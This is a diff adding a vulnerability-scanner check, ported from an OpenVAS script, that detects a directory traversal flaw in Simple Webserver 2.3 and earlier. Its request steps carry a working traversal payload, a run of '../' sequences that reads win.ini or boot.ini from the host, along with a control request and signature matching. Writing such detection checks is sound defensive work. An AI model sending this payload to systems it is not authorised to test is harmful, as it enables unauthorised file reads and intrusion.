@@ -1,0 +1,88 @@
+# Simple Webserver (PMSoftware SWS) <= 2.3 directory traversal
+#
+# Simple Webserver 2.3 and earlier do not sanitise "../" sequences in the request
+# path, so a long run of them climbs out of the document root of the Windows
+# host. The request line carries the traversal directly after "GET " (no leading
+# slash), as the original check sends it.
+#
+# Detection (benign, read-only, QoD 75): GET <54 chars of "../"><windows/win.ini |
+# winnt/win.ini | boot.ini> and match the file content ([fonts] / [extensions] /
+# [boot loader]). Raw tcp_connect keeps the path verbatim.
+#
+# Improvements over the source NASL (2013/gb_sws_dir_traversal_01_2013.nasl,
+# OID 1.3.6.1.4.1.25623.1.0.103632, GPL-2.0-only):
+#   - it only ran on hosts whose banner contained "PMSoftware-SWS"; this feed
+#     probes every HTTP service, so a hidden or renamed Server header is caught;
+#   - a control request for an absent file at the same depth must come back
+#     WITHOUT a file signature, so a server answering win.ini to every path
+#     is not reported (fail-closed).
+uid: 9d5dea4e-22d9-4989-a33e-8e39ca1466ca
+name: "Simple Webserver <= 2.3 directory traversal file read"
+description: |
+  Tests a web server for the directory traversal present in Simple Webserver
+  (PMSoftware SWS) 2.3 and earlier, which serves files outside its document
+  root when the request path starts with a long run of "../" sequences. The
+  feed sends such a request over a raw socket (so the path is not normalised)
+  for windows/win.ini, winnt/win.ini and boot.ini, and reports a finding when
+  the reply carries the content of one of these standard Windows files. A
+  control request for an absent file at the same depth must not return any of
+  them. Only standard configuration files are read; nothing is written.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [simple-webserver, pmsoftware, sws, windows, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "http://www.exploit-db.com/exploits/24072/"
+  - "http://packetstormsecurity.com/files/119687"
+  # OpenVAS/Greenbone NASL 2013/gb_sws_dir_traversal_01_2013.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-read
+    action: set_var
+    var_name: sws_r
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: sws_file
+      over:
+        - "windows/win.ini"
+        - "winnt/win.ini"
+        - "boot.ini"
+
+  - id: init-ctl
+    action: set_var
+    var_name: sws_c
+    var_value: {connected: false, banner: ""}
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET ../../../../../../../../../../../../../../../../../../{{sws_file}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: sws_r
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET ../../../../../../../../../../../../../../../../../../noctis-absent-{{oob_token}}/{{sws_file}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'sws_r.connected == true && type_of(sws_r.banner) == "string" && ereg("\\[(fonts|extensions|boot loader)\\]", sws_r.banner)'
+    store_as: sws_c
+
+  - id: confirm
+    action: match
+    source: sws_r.banner
+    pattern: "(?i)\\[(fonts|extensions|boot loader)\\]"
+    condition: 'sws_c.connected == true && !ereg("\\[(fonts|extensions|boot loader)\\]", sws_c.banner)'
+    on_match:
+      finding:
+        title: "Simple Webserver directory traversal: Windows file read"
+        description: "The server returned the content of a standard Windows configuration file for a request path made of ../ sequences, while an absent file at the same depth returned none."
+        remediation: "Replace Simple Webserver with a maintained web server; version 2.3 and earlier do not sanitise request paths."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET ../../../../../../../../../../../../../../../../../../{{sws_file}} returned the content of the file: {{sws_r.banner}}"
+      stop: true
